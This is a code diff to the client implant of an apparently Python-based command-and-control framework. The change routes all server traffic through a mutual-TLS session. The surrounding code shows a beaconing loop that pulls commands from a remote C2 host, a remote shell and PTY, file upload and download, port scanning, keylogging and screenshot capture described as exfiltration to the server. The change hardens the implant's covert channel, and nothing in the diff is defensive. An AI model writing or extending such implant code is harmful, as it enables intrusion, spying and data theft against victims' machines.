@@ -4,13 +4,14 @@ import sys
 import time
 from os import getenv, uname, path
 from time import time as _time
-from requests import get, post, put, exceptions
+from requests import RequestException, Session
 from pyzipper import AESZipFile, ZIP_LZMA, WZ_AES
 
 from c2.crypto.encryption import create_cipher
 from c2.client.beacon import jittered_sleep
 from c2.client.commands import run_shell_command, change_directory
 from c2.client.pty_shell import PTYSession
+from c2.transport.mtls import client_session_from_config
 from config import Config, ensure_config, get_port
 from config.profile_handler import (
     build_request_headers,
@@ -92,7 +93,14 @@ def run_client(
 
     server_host = host or cfg.get("network", {}).get("c2_server") or "localhost"
     server_port = get_port(cfg, port)
-    base_url = f"http://{server_host}:{server_port}"
+
+    # One session for every request. With mTLS enabled it carries the client
+    # certificate and the optional pin, and the scheme becomes https; otherwise
+    # it behaves like a plain requests session and the wire format is unchanged.
+    mtls_session = client_session_from_config(cfg)
+    session = mtls_session if mtls_session is not None else Session()
+    scheme = "https" if mtls_session is not None else "http"
+    base_url = f"{scheme}://{server_host}:{server_port}"
     client_id = get_client_identifier()
     encrypted_client = cipher.encrypt(client_id.encode()).decode()
 
@@ -133,13 +141,13 @@ def run_client(
             else:
                 post_key = cfg.http.response_key
 
-            post(
+            session.post(
                 url=f"{base_url}{uri}",
                 data={post_key: encrypted},
                 headers=build_headers(request_type),
                 proxies=proxy if proxy else None,
             )
-        except exceptions.RequestException:
+        except RequestException:
             pass
 
     def get_filename(cmd: str) -> str | None:
@@ -155,7 +163,7 @@ def run_client(
         cmd_headers = build_headers("request")
 
         try:
-            resp = get(
+            resp = session.get(
                 url=f"{base_url}{cmd_uri}",
                 headers=cmd_headers,
                 proxies=proxy if proxy else None,
@@ -174,7 +182,7 @@ def run_client(
             if resp.status_code == 404:
                 jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
                 continue
-        except exceptions.RequestException as exc:
+        except RequestException as exc:
             if not warned_unreachable:
                 warned_unreachable = True
                 print(f"cannot reach {base_url} yet ({exc.__class__.__name__}); still retrying.", flush=True)
@@ -204,7 +212,7 @@ def run_client(
             encrypted_fp = cipher.encrypt(filepath.encode()).decode()
             file_uri = get_uri("file_request", append=encrypted_fp)
             try:
-                with get(
+                with session.get(
                     url=f"{base_url}{file_uri}",
                     stream=True,
                     headers=build_headers("file_request"),
@@ -229,7 +237,7 @@ def run_client(
             try:
                 with open(filepath, "rb") as f:
                     encrypted_file = cipher.encrypt(f.read())
-                    put(
+                    session.put(
                         f"{base_url}{upload_uri}/{encrypted_fn}",
                         data=encrypted_file,
                         stream=True,
@@ -299,7 +307,10 @@ def run_client(
             _handle_module_cmd("portscan", command[len("client scan"):], post_output)
 
         elif command.startswith("client screenshot"):
-            _handle_screenshot(command, base_url, cipher, post_output, get_uri, build_headers, proxy)
+            _handle_screenshot(
+                command, base_url, cipher, post_output, get_uri, build_headers,
+                proxy, session=session,
+            )
 
         elif command.startswith("client keylog"):
             _handle_module_cmd("keylogger", command[len("client keylog"):], post_output)
@@ -470,7 +481,7 @@ def _handle_module(command, post_output):
         post_output(f"Module error: {e}\n")
 
 
-def _handle_screenshot(command: str, base_url: str, cipher, post_output, get_uri, build_headers, proxy):
+def _handle_screenshot(command: str, base_url: str, cipher, post_output, get_uri, build_headers, proxy, session=None):
     """Capture screenshot and exfiltrate to server."""
     args = command.split()[2:] if len(command.split()) > 2 else []
     output_path = " ".join(args) if args else None
@@ -488,8 +499,9 @@ def _handle_screenshot(command: str, base_url: str, cipher, post_output, get_uri
         
         encrypted_fn = cipher.encrypt(filename.encode()).decode()
         upload_uri = get_uri("file_upload")
-        
-        put(
+
+        client_ = session if session is not None else Session()
+        client_.put(
             f"{base_url}{upload_uri}/{encrypted_fn}",
             data=encrypted_file,
             stream=True,
